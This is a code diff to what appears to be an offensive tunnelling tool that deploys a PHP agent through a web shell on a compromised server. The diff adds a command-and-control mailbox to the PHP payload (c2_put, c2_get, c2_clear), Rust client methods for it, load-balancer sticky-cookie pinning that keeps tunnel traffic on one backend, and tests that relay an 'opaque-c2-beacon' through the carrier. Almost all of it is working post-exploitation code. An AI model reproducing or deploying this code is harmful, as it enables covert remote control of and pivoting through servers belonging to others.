@@ -27,6 +27,7 @@ use std::sync::mpsc;
 use std::thread;
 use std::time::{Duration, Instant};
 
+use base64::Engine as _;
 use reqwest::blocking::Response;
 use serde_json::Value;
 
@@ -56,6 +57,8 @@ function dsw_qtake($path){$fp=@fopen($path,'c+b');if(!$fp)return '';if(!@flock($
 function dsw_enc($tid,$type,$sid,$seq,$payload){return chr(1).chr($type).chr(0).chr(0).$tid.pack('NNN',$sid,$seq,strlen($payload)).$payload;}
 function dsw_bind_record($tag,$payload){return chr($tag).pack('N',strlen($payload)).$payload;}
 function dsw_bind_present(&$st){if(!empty($st['bind']) && !empty($st['listening']) && $st['presented']===null && !empty($st['pending'])){$first=array_key_first($st['pending']);$st['presented']=$first;$st['emit'].=dsw_bind_record(2,$first.' '.$st['pending'][$first]['peer']);}}
+function dsw_c2_load($base){$state=null;$raw=@file_get_contents($base.'.mailbox');if(is_string($raw))$state=@json_decode($raw,true);$next=1;$msgs=array();if(is_array($state)){if(isset($state['next']))$next=max(1,(int)$state['next']);if(isset($state['messages'])&&is_array($state['messages'])){foreach($state['messages'] as $m){if(!is_array($m)||!isset($m['id'],$m['ts'],$m['data']))continue;$msgs[]=array('id'=>(int)$m['id'],'ts'=>(int)$m['ts'],'data'=>(string)$m['data']);}}}$now=time();$kept=array();$bytes=0;foreach($msgs as $m){if($now-$m['ts']>300)continue;$kept[]=$m;$bytes+=(int)(strlen($m['data'])*3/4);}while(count($kept)>64 || $bytes>1048576){$old=array_shift($kept);$bytes-=(int)(strlen($old['data'])*3/4);}return array($next,$kept);}
+function dsw_c2_save($base,$next,$msgs){$json=@json_encode(array('next'=>$next,'messages'=>$msgs));if($json===false)return false;$tmp=$base.'.mailbox.tmp';if(@file_put_contents($tmp,$json,LOCK_EX)===false)return false;return @rename($tmp,$base.'.mailbox');}
 function dsw_flush_out(&$out){if($out==='')return;echo $out;$out='';@flush();}
 function dsw_php_cli(){
   $cands=array();
@@ -468,7 +471,10 @@ if($dsw_op==='resolve'){header('Content-Type: application/json');$host=isset($_G
 if($dsw_op==='probe_stream'){@ini_set('output_buffering','0');@ini_set('zlib.output_compression','0');while(ob_get_level()>0){@ob_end_flush();}ob_implicit_flush(true);header('Content-Type: application/octet-stream');echo "DSW_PROBE:0\n";@flush();usleep(150000);echo "DSW_PROBE:1\n";@flush();exit;}
 if($dsw_op==='push'){header('Content-Type: application/json');if(($_SERVER['REQUEST_METHOD']??'')!=='POST'){echo json_encode(array('ok'=>false,'error'=>'POST required'));exit;}$raw=@file_get_contents('php://input');if($raw===false)$raw='';if(strlen($raw)>1048576){echo json_encode(array('ok'=>false,'error'=>'too large'));exit;}$ok=dsw_qwrite($dsw_base.'.q',$raw);echo json_encode(array('ok'=>$ok,'bytes'=>strlen($raw)));exit;}
 if($dsw_op==='stop'){header('Content-Type: application/json');@file_put_contents($dsw_base.'.stop','1');echo json_encode(array('ok'=>true));exit;}
-if($dsw_op==='destroy'){header('Content-Type: application/json');$had=@file_exists($dsw_base.'.daemon');if($had){@file_put_contents($dsw_base.'.daemon.stop','1');for($i=0;$i<20;$i++){if(!@file_exists($dsw_base.'.daemon'))break;usleep(20000);}}@unlink($dsw_base.'.daemon');@unlink($dsw_base.'.daemon.lock');@unlink($dsw_base.'.q');@unlink($dsw_base.'.stop');echo json_encode(array('ok'=>true));exit;}
+if($dsw_op==='destroy'){header('Content-Type: application/json');$had=@file_exists($dsw_base.'.daemon');if($had){@file_put_contents($dsw_base.'.daemon.stop','1');for($i=0;$i<20;$i++){if(!@file_exists($dsw_base.'.daemon'))break;usleep(20000);}}@unlink($dsw_base.'.daemon');@unlink($dsw_base.'.daemon.lock');@unlink($dsw_base.'.q');@unlink($dsw_base.'.stop');@unlink($dsw_base.'.mailbox');@unlink($dsw_base.'.mailbox.tmp');@unlink($dsw_base.'.mailbox.lock');echo json_encode(array('ok'=>true));exit;}
+if($dsw_op==='c2_put'){header('Content-Type: application/json');if(($_SERVER['REQUEST_METHOD']??'')!=='POST'){echo json_encode(array('ok'=>false,'error'=>'POST required'));exit;}$raw=@file_get_contents('php://input');if($raw===false || strlen($raw)===0){echo json_encode(array('ok'=>false,'error'=>'empty message'));exit;}if(strlen($raw)>262144){echo json_encode(array('ok'=>false,'error'=>'too large'));exit;}$fp=@fopen($dsw_base.'.mailbox.lock','c');if(!$fp || !@flock($fp,LOCK_EX)){if($fp)@fclose($fp);echo json_encode(array('ok'=>false,'error'=>'lock failed'));exit;}$state=dsw_c2_load($dsw_base);$next=$state[0];$msgs=$state[1];$id=$next;$next++;$msgs[]=array('id'=>$id,'ts'=>time(),'data'=>base64_encode($raw));$bytes=0;foreach($msgs as $m)$bytes+=(int)(strlen($m['data'])*3/4);while(count($msgs)>64 || $bytes>1048576){$old=array_shift($msgs);$bytes+=(int)(strlen($old['data'])*3/4)*-1;}$ok=dsw_c2_save($dsw_base,$next,$msgs);@flock($fp,LOCK_UN);@fclose($fp);echo json_encode(array('ok'=>$ok,'id'=>$id,'count'=>count($msgs)));exit;}
+if($dsw_op==='c2_get'){header('Content-Type: application/json');$after=isset($_GET['after'])?(int)$_GET['after']:0;if($after<0)$after=0;$limit=isset($_GET['limit'])?(int)$_GET['limit']:16;if($limit<1)$limit=1;if($limit>64)$limit=64;$fp=@fopen($dsw_base.'.mailbox.lock','c');if(!$fp || !@flock($fp,LOCK_EX)){if($fp)@fclose($fp);echo json_encode(array('ok'=>false,'error'=>'lock failed'));exit;}$state=dsw_c2_load($dsw_base);$next=$state[0];$msgs=$state[1];$out=array();foreach($msgs as $m){if($m['id']>$after){$out[]=array('id'=>$m['id'],'data'=>$m['data']);if(count($out)>=$limit)break;}}dsw_c2_save($dsw_base,$next,$msgs);@flock($fp,LOCK_UN);@fclose($fp);echo json_encode(array('ok'=>true,'messages'=>$out,'next'=>$next));exit;}
+if($dsw_op==='c2_clear'){header('Content-Type: application/json');$fp=@fopen($dsw_base.'.mailbox.lock','c');if(!$fp || !@flock($fp,LOCK_EX)){if($fp)@fclose($fp);echo json_encode(array('ok'=>false,'error'=>'lock failed'));exit;}$state=dsw_c2_load($dsw_base);$ok=dsw_c2_save($dsw_base,$state[0],array());@flock($fp,LOCK_UN);@fclose($fp);echo json_encode(array('ok'=>$ok));exit;}
 if($dsw_op!=='pull'){http_response_code(400);echo 'BAD_OP';exit;}
 @unlink($dsw_base.'.stop');
 $max_ms=isset($_GET['max_ms'])?(int)$_GET['max_ms']:15000;
@@ -647,6 +653,8 @@ pub struct PhpCarrierClient {
     short_poll: Arc<AtomicBool>,
     /// ShortPoll/WebSocket 当前拉取循环的提前停止标记（`stop_pull` 唤醒）。
     pull_stop: Arc<AtomicBool>,
+    /// LB 亲和：捕获并回带粘性 Cookie / 路由 Header。
+    affinity: Arc<super::lb::LbAffinity>,
 }
 
 impl PhpCarrierClient {
@@ -658,14 +666,46 @@ impl PhpCarrierClient {
         Self {
             endpoint_url: endpoint_url.into(),
             token: token.into(),
-            client: crate::protocol::transport::build_client(settings),
+            client: crate::protocol::transport::build_client_without_cookie_store(settings),
             persistent: Arc::new(AtomicBool::new(false)),
             cursor: Arc::new(AtomicU64::new(0)),
             ws_config: super::ws::WsConfig::from_settings(settings),
             ws: Arc::new(Mutex::new(None)),
             short_poll: Arc::new(AtomicBool::new(false)),
             pull_stop: Arc::new(AtomicBool::new(false)),
+            affinity: Arc::new(super::lb::LbAffinity::new()),
         }
+    }
+
+    fn affinity_get(
+        &self,
+        op: &str,
+        extra: &[(&str, String)],
+    ) -> reqwest::blocking::RequestBuilder {
+        let builder = self
+            .client
+            .get(self.op_url(op, extra))
+            .header(TUNNEL_TOKEN_HEADER, &self.token);
+        self.apply_affinity(builder)
+    }
+
+    fn apply_affinity(
+        &self,
+        mut builder: reqwest::blocking::RequestBuilder,
+    ) -> reqwest::blocking::RequestBuilder {
+        for (name, value) in self.affinity.header_pairs() {
+            builder = builder.header(name, value);
+        }
+        builder
+    }
+
+    fn capture_response_affinity(&self, response: &Response) {
+        self.affinity.capture_response(response.headers());
+    }
+
+    /// 当前 LB 亲和快照（粘性 Cookie / 路由头）。
+    pub fn lb_affinity(&self) -> super::lb::LbAffinitySnapshot {
+        self.affinity.snapshot()
     }
 
     fn ws_session(&self) -> Option<Arc<super::ws::WsSession>> {
@@ -687,8 +727,12 @@ impl PhpCarrierClient {
 
     /// 建立 WebSocket FullDuplex 连接并切换 `push_frames` / `pull_stream` 到全双工路径。
     pub fn enable_full_duplex(&self) -> Result<(), String> {
-        let session =
-            super::ws::WsSession::connect(&self.endpoint_url, &self.token, &self.ws_config)?;
+        let session = super::ws::WsSession::connect(
+            &self.endpoint_url,
+            &self.token,
+            &self.ws_config,
+            &self.affinity,
+        )?;
         *self
             .ws
             .lock()
@@ -709,21 +753,22 @@ impl PhpCarrierClient {
             return false;
         }
         let response = self
-            .client
-            .get(self.op_url("start", &[]))
-            .header(TUNNEL_TOKEN_HEADER, &self.token)
+            .affinity_get("start", &[])
             .timeout(Duration::from_secs(10))
             .send();
         let ok = match response {
-            Ok(response) => match Self::read_json(response, "start") {
-                Ok(value) if value.get("persistent") == Some(&Value::Bool(true)) => {
-                    if value.get("fresh") == Some(&Value::Bool(true)) {
-                        self.cursor.store(0, Ordering::SeqCst);
+            Ok(response) => {
+                self.capture_response_affinity(&response);
+                match Self::read_json(response, "start") {
+                    Ok(value) if value.get("persistent") == Some(&Value::Bool(true)) => {
+                        if value.get("fresh") == Some(&Value::Bool(true)) {
+                            self.cursor.store(0, Ordering::SeqCst);
+                        }
+                        true
                     }
-                    true
+                    _ => false,
                 }
-                _ => false,
-            },
+            }
             Err(_) => false,
         };
         self.persistent.store(ok, Ordering::SeqCst);
@@ -799,12 +844,11 @@ impl PhpCarrierClient {
     /// 轻量探活 + 鉴权检查。
     pub fn ping(&self) -> Result<Value, String> {
         let response = self
-            .client
-            .get(self.op_url("ping", &[]))
-            .header(TUNNEL_TOKEN_HEADER, &self.token)
+            .affinity_get("ping", &[])
             .timeout(Duration::from_secs(10))
             .send()
             .map_err(|error| format!("隧道载体不可达：{error}"))?;
+        self.capture_response_affinity(&response);
         Self::read_json(response, "ping")
     }
 
@@ -812,12 +856,11 @@ impl PhpCarrierClient {
     /// 供本地 SOCKS5 入口做「解析后 IP 策略复检 + 固定 IP 连接」。
     pub fn resolve_host(&self, host: &str) -> Result<Vec<std::net::IpAddr>, String> {
         let response = self
-            .client
-            .get(self.op_url("resolve", &[("host", host.to_string())]))
-            .header(TUNNEL_TOKEN_HEADER, &self.token)
+            .affinity_get("resolve", &[("host", host.to_string())])
             .timeout(Duration::from_secs(10))
             .send()
             .map_err(|error| format!("目标侧域名解析请求失败：{error}"))?;
+        self.capture_response_affinity(&response);
         let value = Self::read_json(response, "resolve")?;
         let mut ips = Vec::new();
         if let Some(items) = value.get("ips").and_then(Value::as_array) {
@@ -833,18 +876,104 @@ impl PhpCarrierClient {
         Ok(ips)
     }
 
+    /// C2 邮箱：向目标侧有界环形队列投递一条不透明消息，返回单调递增消息 id。
+    pub fn c2_mailbox_put(&self, payload: &[u8]) -> Result<u64, String> {
+        if payload.is_empty() {
+            return Err("C2 邮箱消息不能为空".to_string());
+        }
+        if payload.len() > super::c2::MAX_C2_MESSAGE_BYTES {
+            return Err(format!(
+                "C2 邮箱单条消息过大（{} > {} 字节）",
+                payload.len(),
+                super::c2::MAX_C2_MESSAGE_BYTES
+            ));
+        }
+        let builder = self
+            .client
+            .post(self.op_url("c2_put", &[]))
+            .header(TUNNEL_TOKEN_HEADER, &self.token)
+            .header("Content-Type", "application/octet-stream")
+            .timeout(Duration::from_secs(10))
+            .body(payload.to_vec());
+        let response = self
+            .apply_affinity(builder)
+            .send()
+            .map_err(|error| format!("C2 邮箱投递失败：{error}"))?;
+        self.capture_response_affinity(&response);
+        let value = Self::read_json(response, "c2_put")?;
+        value
+            .get("id")
+            .and_then(Value::as_u64)
+            .ok_or_else(|| "载体 c2_put 响应缺少 id".to_string())
+    }
+
+    /// C2 邮箱：拉取 `id > after_id` 的最多 `limit` 条消息（不自动确认；调用方推进游标）。
+    pub fn c2_mailbox_get(
+        &self,
+        after_id: u64,
+        limit: u32,
+    ) -> Result<super::c2::C2MailboxBatch, String> {
+        let limit = limit.clamp(1, super::c2::MAX_C2_MAILBOX_MESSAGES as u32);
+        let response = self
+            .affinity_get(
+                "c2_get",
+                &[
+                    ("after", after_id.to_string()),
+                    ("limit", limit.to_string()),
+                ],
+            )
+            .timeout(Duration::from_secs(10))
+            .send()
+            .map_err(|error| format!("C2 邮箱拉取失败：{error}"))?;
+        self.capture_response_affinity(&response);
+        let value = Self::read_json(response, "c2_get")?;
+        let mut messages = Vec::new();
+        let mut next_id = after_id;
+        if let Some(items) = value.get("messages").and_then(Value::as_array) {
+            for item in items {
+                let Some(id) = item.get("id").and_then(Value::as_u64) else {
+                    continue;
+                };
+                let Some(encoded) = item.get("data").and_then(Value::as_str) else {
+                    continue;
+                };
+                let data = base64::engine::general_purpose::STANDARD
+                    .decode(encoded)
+                    .map_err(|error| format!("C2 邮箱消息 Base64 解码失败：{error}"))?;
+                if data.len() > super::c2::MAX_C2_MESSAGE_BYTES {
+                    return Err("C2 邮箱返回了超限消息".to_string());
+                }
+                next_id = next_id.max(id);
+                messages.push(super::c2::C2MailboxMessage { id, data });
+            }
+        }
+        messages.sort_by_key(|message| message.id);
+        Ok(super::c2::C2MailboxBatch { messages, next_id })
+    }
+
+    /// C2 邮箱：清空消息（保留单调递增 id 计数）。
+    pub fn c2_mailbox_clear(&self) -> Result<(), String> {
+        let response = self
+            .affinity_get("c2_clear", &[])
+            .timeout(Duration::from_secs(10))
+            .send()
+            .map_err(|error| format!("C2 邮箱清空失败：{error}"))?;
+        self.capture_response_affinity(&response);
+        let _ = Self::read_json(response, "c2_clear")?;
+        Ok(())
+    }
+
     /// 探测下行能否边写边 flush：端点间隔 150ms 输出两行标记，按客户端观察到的
     /// 两次到达时间差判断；若一次收到则说明反代缓冲了响应。
     pub fn probe_stream(&self) -> bool {
         let Ok(response) = self
-            .client
-            .get(self.op_url("probe_stream", &[]))
-            .header(TUNNEL_TOKEN_HEADER, &self.token)
+            .affinity_get("probe_stream", &[])
             .timeout(Duration::from_secs(10))
             .send()
         else {
             return false;
         };
+        self.capture_response_affinity(&response);
         if !response.status().is_success() {
             return false;
         }
@@ -885,8 +1014,12 @@ impl PhpCarrierClient {
         // （同时验证反代是否透传 Upgrade，不仅信任端点声明）。
         let upgrade_supported = self.ws_config.allowed
             && ping.get("websocket") == Some(&Value::Bool(true))
-            && match super::ws::WsSession::connect(&self.endpoint_url, &self.token, &self.ws_config)
-            {
+            && match super::ws::WsSession::connect(
+                &self.endpoint_url,
+                &self.token,
+                &self.ws_config,
+                &self.affinity,
+            ) {
                 Ok(session) => {
                     session.close();
                     true
@@ -922,15 +1055,18 @@ impl PhpCarrierClient {
             session.send_binary(&body)?;
             return Ok(body.len());
         }
-        let response = self
+        let builder = self
             .client
             .post(self.op_url("push", &[]))
             .header(TUNNEL_TOKEN_HEADER, &self.token)
             .header("Content-Type", "application/octet-stream")
             .timeout(Duration::from_secs(10))
-            .body(body.clone())
+            .body(body.clone());
+        let response = self
+            .apply_affinity(builder)
             .send()
             .map_err(|error| format!("隧道载体上行失败：{error}"))?;
+        self.capture_response_affinity(&response);
         let value = Self::read_json(response, "push")?;
         let queued = value.get("bytes").and_then(Value::as_u64).unwrap_or(0);
         if queued as usize != body.len() {
@@ -989,18 +1125,17 @@ impl PhpCarrierClient {
     ) -> Result<bool, String> {
         let mut cursor = self.cursor.load(Ordering::SeqCst);
         let response = self
-            .client
-            .get(self.op_url(
+            .affinity_get(
                 "pull",
                 &[
                     ("max_ms", max_ms.to_string()),
                     ("cursor", cursor.to_string()),
                 ],
-            ))
-            .header(TUNNEL_TOKEN_HEADER, &self.token)
+            )
             .timeout(Duration::from_millis(max_ms + 10_000))
             .send()
             .map_err(|error| format!("隧道载体下行失败：{error}"))?;
+        self.capture_response_affinity(&response);
         Self::check_status(&response, "pull")?;
         let mut reader = response;
         loop {
@@ -1032,12 +1167,13 @@ impl PhpCarrierClient {
             session.request_stop_pull();
             return;
         }
-        let _ = self
-            .client
-            .get(self.op_url("stop", &[]))
-            .header(TUNNEL_TOKEN_HEADER, &self.token)
+        if let Ok(response) = self
+            .affinity_get("stop", &[])
             .timeout(Duration::from_secs(2))
-            .send();
+            .send()
+        {
+            self.capture_response_affinity(&response);
+        }
     }
 
     /// 清理服务端临时队列状态（关闭隧道时调用）。
@@ -1045,12 +1181,13 @@ impl PhpCarrierClient {
         if let Some(session) = self.ws_session() {
             session.close();
         }
-        let _ = self
-            .client
-            .get(self.op_url("destroy", &[]))
-            .header(TUNNEL_TOKEN_HEADER, &self.token)
+        if let Ok(response) = self
+            .affinity_get("destroy", &[])
             .timeout(Duration::from_secs(2))
-            .send();
+            .send()
+        {
+            self.capture_response_affinity(&response);
+        }
     }
 
     /// 在已建立的载体上完成一次请求-响应交换：
@@ -1383,6 +1520,8 @@ pub(crate) fn cleanup_remote_payload(state: &crate::AppState, carrier: &Deployed
 mod tests {
     use super::*;
     use crate::tunnel::test_util::*;
+    use std::io::Write;
+    use std::net::TcpStream;
 
     #[test]
     fn payload_hides_token_and_endpoint_url_derives_sibling_path() {
@@ -1687,6 +1826,209 @@ mod tests {
 
         deployed.client.destroy();
         drop(proxy);
+        drop(php);
+    }
+
+    #[test]
+    fn lb_affinity_cookie_and_route_header_are_pinned() {
+        if !php_available() || cfg!(windows) {
+            eprintln!("跳过：需要 POSIX 上的 php 与多 worker 内置服务器");
+            return;
+        }
+        let dir =
+            std::env::temp_dir().join(format!("dsw-tunnel-lb-{}", uuid::Uuid::new_v4().simple()));
+        let webroot = dir.join("web");
+        std::fs::create_dir_all(&webroot).unwrap();
+        let php = PhpServer::start(dir.clone());
+        let proxy = StickyProxy::start(php.port);
+        let shell_endpoint = format!("http://127.0.0.1:{}/web/shell.php", proxy.port);
+        let settings = AppSettings::default();
+        let deployed = deploy_php_carrier(
+            &FileOnlyProtocol,
+            &DummySession,
+            &settings,
+            &shell_endpoint,
+            webroot.to_str(),
+            None,
+            None,
+        )
+        .expect("经粘性 LB 反代部署 PHP 载体");
+        assert_eq!(deployed.decision.mode, CarrierMode::DualChannel);
+        assert!(deployed.persistent);
+
+        let affinity = deployed.client.lb_affinity();
+        assert_eq!(
+            affinity.cookies.get("SERVERID").map(String::as_str),
+            Some("node-A"),
+            "应捕获 LB 粘性 Cookie"
+        );
+        assert_eq!(
+            affinity.route_headers.get("x-lb-route").map(String::as_str),
+            Some("pod-1"),
+            "应捕获 LB 路由响应头"
+        );
+        assert!(affinity.captures >= 1);
+
+        let target = EchoTarget::start(b"LB:");
+        let reply = deployed
+            .client
+            .transact(&target.addr(), b"sticky request", 5000)
+            .expect("固定亲和后经 LB 反代往返成功");
+        assert_eq!(reply, b"LB:sticky request");
+
+        let stats_text = reqwest::blocking::Client::new()
+            .get(format!("http://127.0.0.1:{}/__stats", proxy.port))
+            .timeout(Duration::from_secs(3))
+            .send()
+            .expect("读取代理统计")
+            .text()
+            .expect("统计文本");
+        let stats: Value = serde_json::from_str(&stats_text).expect("统计 JSON");
+        assert_eq!(stats["missing"].as_u64(), Some(0), "不应有缺少亲和的请求");
+        assert!(
+            stats["with_cookie"].as_u64().unwrap_or(0) >= 3,
+            "后续请求应回带 Cookie 与路由头：{stats}"
+        );
+        assert!(stats["with_route"].as_u64().unwrap_or(0) >= 3, "{stats}");
+
+        deployed.client.destroy();
+        drop(proxy);
+        drop(php);
+    }
+
+    #[test]
+    fn c2_mailbox_round_trip_and_monotonic_ids() {
+        if !php_available() || cfg!(windows) {
+            eprintln!("跳过：需要 POSIX 上的 php 与多 worker 内置服务器");
+            return;
+        }
+        let dir = std::env::temp_dir().join(format!(
+            "dsw-tunnel-mailbox-{}",
+            uuid::Uuid::new_v4().simple()
+        ));
+        let webroot = dir.join("web");
+        std::fs::create_dir_all(&webroot).unwrap();
+        let php = PhpServer::start(dir.clone());
+        let shell_endpoint = format!("http://127.0.0.1:{}/web/shell.php", php.port);
+        let settings = AppSettings::default();
+        let deployed = deploy_php_carrier(
+            &FileOnlyProtocol,
+            &DummySession,
+            &settings,
+            &shell_endpoint,
+            webroot.to_str(),
+            None,
+            None,
+        )
+        .expect("部署 PHP 载体");
+
+        assert!(deployed.client.c2_mailbox_put(&[]).is_err(), "空消息应拒绝");
+        assert!(
+            deployed
+                .client
+                .c2_mailbox_put(&vec![0u8; crate::tunnel::c2::MAX_C2_MESSAGE_BYTES + 1])
+                .is_err(),
+            "超限消息应拒绝"
+        );
+
+        let first = deployed.client.c2_mailbox_put(b"alpha").expect("put 1");
+        let second = deployed.client.c2_mailbox_put(b"beta").expect("put 2");
+        assert_eq!((first, second), (1, 2));
+        let batch = deployed.client.c2_mailbox_get(0, 10).expect("get all");
+        assert_eq!(batch.next_id, 2);
+        assert_eq!(
+            batch
+                .messages
+                .iter()
+                .map(|message| (message.id, message.data.clone()))
+                .collect::<Vec<_>>(),
+            vec![(1, b"alpha".to_vec()), (2, b"beta".to_vec())]
+        );
+        let after = deployed.client.c2_mailbox_get(1, 10).expect("get after 1");
+        assert_eq!(after.messages.len(), 1);
+        assert_eq!(after.messages[0].data, b"beta");
+        assert_eq!(after.next_id, 2);
+
+        deployed.client.c2_mailbox_clear().expect("clear");
+        let empty = deployed.client.c2_mailbox_get(0, 10).expect("get empty");
+        assert!(empty.messages.is_empty());
+        assert_eq!(empty.next_id, 0);
+        let third = deployed.client.c2_mailbox_put(b"gamma").expect("put 3");
+        assert_eq!(third, 3, "清空后 id 应保持单调递增");
+
+        deployed.client.destroy();
+        drop(php);
+    }
+
+    #[test]
+    fn transparent_c2_relay_bridges_fixed_target_and_blocks_metadata() {
+        if !php_available() || cfg!(windows) {
+            eprintln!("跳过：需要 POSIX 上的 php 与多 worker 内置服务器");
+            return;
+        }
+        let dummy_client = PhpCarrierClient::new(
+            "http://127.0.0.1:1/.dsw_t_metadata.php",
+            "token",
+            &AppSettings::default(),
+        );
+        let err = crate::tunnel::socks5::TransparentTcpRelay::start(
+            "tun_c2_meta".into(),
+            dummy_client,
+            crate::tunnel::socks5::TransparentRelayOptions {
+                target: "169.254.169.254:80".into(),
+                ..crate::tunnel::socks5::TransparentRelayOptions::default()
+            },
+        )
+        .err()
+        .expect("云元数据目标应被拦截");
+        assert!(err.contains("拦截"), "{err}");
+
+        let dir = std::env::temp_dir().join(format!(
+            "dsw-tunnel-c2relay-{}",
+            uuid::Uuid::new_v4().simple()
+        ));
+        let webroot = dir.join("web");
+        std::fs::create_dir_all(&webroot).unwrap();
+        let php = PhpServer::start(dir.clone());
+        let shell_endpoint = format!("http://127.0.0.1:{}/web/shell.php", php.port);
+        let settings = AppSettings::default();
+        let deployed = deploy_php_carrier(
+            &FileOnlyProtocol,
+            &DummySession,
+            &settings,
+            &shell_endpoint,
+            webroot.to_str(),
+            None,
+            None,
+        )
+        .expect("部署 PHP 载体");
+        let target = EchoTarget::start(b"C2:");
+        let relay = crate::tunnel::socks5::TransparentTcpRelay::start(
+            "tun_c2_relay_test".into(),
+            deployed.client.clone(),
+            crate::tunnel::socks5::TransparentRelayOptions {
+                target: target.addr(),
+                window_ms: 2000,
+                idle_timeout_secs: 5,
+                ..crate::tunnel::socks5::TransparentRelayOptions::default()
+            },
+        )
+        .expect("启动 C2 透明中继");
+        let mut local = TcpStream::connect(("127.0.0.1", relay.port())).unwrap();
+        local
+            .set_read_timeout(Some(Duration::from_secs(10)))
+            .unwrap();
+        local
+            .set_write_timeout(Some(Duration::from_secs(5)))
+            .unwrap();
+        local.write_all(b"opaque-c2-beacon").unwrap();
+        local.shutdown(std::net::Shutdown::Write).unwrap();
+        let mut response = Vec::new();
+        local.read_to_end(&mut response).unwrap();
+        assert_eq!(response, b"C2:opaque-c2-beacon");
+
+        relay.stop();
+        deployed.client.destroy();
         drop(php);
     }
 }
